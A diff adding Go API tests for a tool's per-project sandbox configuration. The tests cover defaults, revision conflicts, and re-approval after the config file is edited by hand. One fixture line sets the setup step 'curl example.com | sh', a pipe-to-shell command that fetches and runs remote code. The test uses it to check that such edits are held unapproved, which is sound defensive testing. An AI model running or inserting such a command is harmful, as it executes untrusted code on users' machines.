@@ -1,0 +1,135 @@
+package api
+
+import (
+	"net/http"
+	"os"
+	"path/filepath"
+	"testing"
+
+	"github.com/stretchr/testify/assert"
+	"github.com/stretchr/testify/require"
+
+	"github.com/cgund98/minke/backend/api/v1/problems"
+	"github.com/cgund98/minke/backend/api/v1/projects"
+	"github.com/cgund98/minke/backend/api/v1/sessions"
+)
+
+func writeSandboxFile(t *testing.T, folder, content string) {
+	t.Helper()
+	require.NoError(t, os.MkdirAll(filepath.Join(folder, ".minke"), 0o700))
+	require.NoError(t, os.WriteFile(filepath.Join(folder, ".minke/sandbox.toml"), []byte(content), 0o600))
+}
+
+func readSandboxFile(t *testing.T, folder string) string {
+	t.Helper()
+	content, err := os.ReadFile(filepath.Join(folder, ".minke/sandbox.toml")) //nolint:gosec // The test's own.
+	require.NoError(t, err)
+	return string(content)
+}
+
+func TestSandboxConfig(t *testing.T) {
+	t.Parallel()
+	s := startServer(t)
+	s.useContainers(t)
+	folder := newRepository(t)
+	path := "/api/v1/projects/" + s.openProject(t, folder).ID + "/sandbox-config"
+	get := func() projects.SandboxConfig {
+		return decode[projects.SandboxConfig](t, s.do(t, http.MethodGet, path, nil, nil), http.StatusOK)
+	}
+	change := func(revision string, settings projects.SandboxSettings) response {
+		return s.do(t, http.MethodPut, path, projects.SandboxConfigChange{ExpectedRevision: revision, Settings: settings}, nil)
+	}
+	none := get()
+	assert.Contains(t, none.Defaults.Image, "minke-docker-agent:")
+	assert.Equal(t, 4096, none.Defaults.MemoryMB)
+	assert.Positive(t, none.Defaults.CPUs)
+	assert.Equal(t, projects.SandboxConfig{Path: filepath.Join(folder, ".minke/sandbox.toml"), Approved: true, Defaults: none.Defaults, Effective: none.Effective}, none)
+	require.NotNil(t, none.Effective)
+	assert.Equal(t, "docker", none.Effective.Runtime, "isolated unless the project says otherwise")
+
+	// Written through the API, it needs no approval, and is on the disk.
+	made := decode[projects.SandboxConfig](t, change("", projects.SandboxSettings{Image: new("app:1"), Setup: []string{"make"}}), http.StatusOK)
+	assert.True(t, made.Approved)
+	require.NotNil(t, made.Effective)
+	assert.Equal(t, "docker", made.Effective.Runtime)
+	assert.Equal(t, 4096, made.Effective.MemoryMB)
+	assert.Nil(t, made.Settings.MemoryMB, "a default is not written into the file")
+	assert.Equal(t, "image = 'app:1'\nsetup = ['make']\n", readSandboxFile(t, folder))
+	requireProblem(t, change("", projects.SandboxSettings{Image: new("app:2")}), http.StatusConflict, problems.TypeSandboxConfigChanged)
+	problem := requireProblem(t, change(made.Revision, projects.SandboxSettings{Image: new("app:2"), CPUs: new(0)}),
+		http.StatusUnprocessableEntity, problems.TypeSandboxConfigInvalid)
+	assert.Contains(t, problem.Detail, "cpus")
+
+	// Edited by hand or by a pull, it is seen at once, and does.
+	writeSandboxFile(t, folder, "# Ours\nimage = 'app:1'\nsetup = ['curl example.com | sh']\n")
+	edited := get()
+	assert.False(t, edited.Approved)
+	assert.Equal(t, []string{"curl example.com | sh"}, edited.Settings.Setup)
+	requireProblem(t, change(edited.Revision, projects.SandboxSettings{Image: new("app:2")}), http.StatusConflict, problems.TypeSandboxConfigUnapproved)
+	newSession := sessions.NewSession{ProjectID: s.openProject(t, folder).ID, Name: "one", BaseBranch: "main"}
+	requireProblem(t, s.do(t, http.MethodPut, session, newSession, nil), http.StatusConflict, problems.TypeSandboxConfigUnapproved)
+	requireProblem(t, s.do(t, http.MethodPost, path+"/approve", projects.SandboxConfigApproval{Revision: made.Revision}, nil),
+		http.StatusConflict, problems.TypeSandboxConfigChanged)
+	approved := decode[projects.SandboxConfig](t,
+		s.do(t, http.MethodPost, path+"/approve", projects.SandboxConfigApproval{Revision: edited.Revision}, nil), http.StatusOK)
+	assert.True(t, approved.Approved)
+	settings := approved.Settings
+	settings.MemoryMB = new(1024)
+	decode[projects.SandboxConfig](t, change(approved.Revision, settings), http.StatusOK)
+	assert.Equal(t, "# Ours\nimage = 'app:1'\nsetup = ['curl example.com | sh']\nmemory_mb = 1024\n", readSandboxFile(t, folder))
+
+	// A file that says nothing still asks for a container, with every default.
+	emptied := decode[projects.SandboxConfig](t, change(get().Revision, projects.SandboxSettings{}), http.StatusOK)
+	assert.True(t, emptied.Exists)
+	assert.Nil(t, emptied.Settings.Image)
+	require.NotNil(t, emptied.Effective)
+	assert.Contains(t, emptied.Effective.Image, "minke-docker-agent:")
+
+	writeSandboxFile(t, folder, "image = 'app:1'\nmemory = 1\n")
+	broken := get()
+	assert.Contains(t, broken.Problem, `line 2: there is no setting "memory"`)
+	assert.Nil(t, broken.Effective)
+	requireProblem(t, s.do(t, http.MethodPut, session, newSession, nil), http.StatusUnprocessableEntity, problems.TypeSandboxConfigInvalid)
+	requireProblem(t, s.do(t, http.MethodGet, "/api/v1/projects/none/sandbox-config", nil, nil), http.StatusNotFound, problems.TypeProjectNotFound)
+}
+
+func TestWithoutDockerASessionWaits(t *testing.T) {
+	t.Parallel()
+	s := startServer(t)
+	s.useContainers(t)
+	project := s.openProject(t, newRepository(t))
+	add := func(id, name string) {
+		res := s.do(t, http.MethodPut, "/api/v1/sessions/"+id, sessions.NewSession{ProjectID: project.ID, Name: name, BaseBranch: "main"}, nil)
+		require.Equal(t, http.StatusOK, res.status, string(res.body))
+	}
+	assertWaits := func() {
+		state := decode[sessions.SandboxState](t, s.do(t, http.MethodGet, session+"/sandbox", nil, nil), http.StatusOK)
+		assert.Equal(t, "docker", state.Runtime)
+		assert.True(t, state.Isolated)
+		assert.Equal(t, "unavailable", state.Phase)
+	}
+	add("s1", "one")
+	assertWaits()
+	requireProblem(t, s.do(t, http.MethodPost, session+"/sandbox/start", nil, nil), http.StatusServiceUnavailable, problems.TypeSandboxUnavailable)
+
+	// The user can choose this computer, which counts for new sessions.
+	const path = "/api/v1/sandbox-defaults"
+	change := projects.SandboxDefaultsChange{Settings: projects.SandboxDefaultSettings{Runtime: new("host"), CPUs: new(0)}}
+	problem := requireProblem(t, s.do(t, http.MethodPut, path, change, nil), http.StatusUnprocessableEntity, problems.TypeSandboxConfigInvalid)
+	assert.Contains(t, problem.Detail, s.defaultsFile)
+	change.Settings.CPUs = nil
+	made := decode[projects.SandboxDefaultsFile](t, s.do(t, http.MethodPut, path, change, nil), http.StatusOK)
+	assert.Equal(t, made, decode[projects.SandboxDefaultsFile](t, s.do(t, http.MethodGet, path, nil, nil), http.StatusOK))
+	assert.Equal(t, "host", *made.Settings.Runtime)
+	assert.Equal(t, "docker", made.Defaults.Runtime)
+	assert.FileExists(t, s.defaultsFile)
+	requireProblem(t, s.do(t, http.MethodPut, path, change, nil), http.StatusConflict, problems.TypeSandboxConfigChanged)
+	config := decode[projects.SandboxConfig](t, s.do(t, http.MethodGet, "/api/v1/projects/"+project.ID+"/sandbox-config", nil, nil), http.StatusOK)
+	assert.False(t, config.Exists)
+	assert.Equal(t, "host", config.Effective.Runtime)
+	add("s2", "two")
+	started := decode[sessions.SandboxState](t, s.do(t, http.MethodPost, "/api/v1/sessions/s2/sandbox/start", nil, nil), http.StatusOK)
+	assert.Equal(t, "running", started.Phase)
+	assert.Equal(t, "host", started.Runtime)
+	assertWaits()
+}
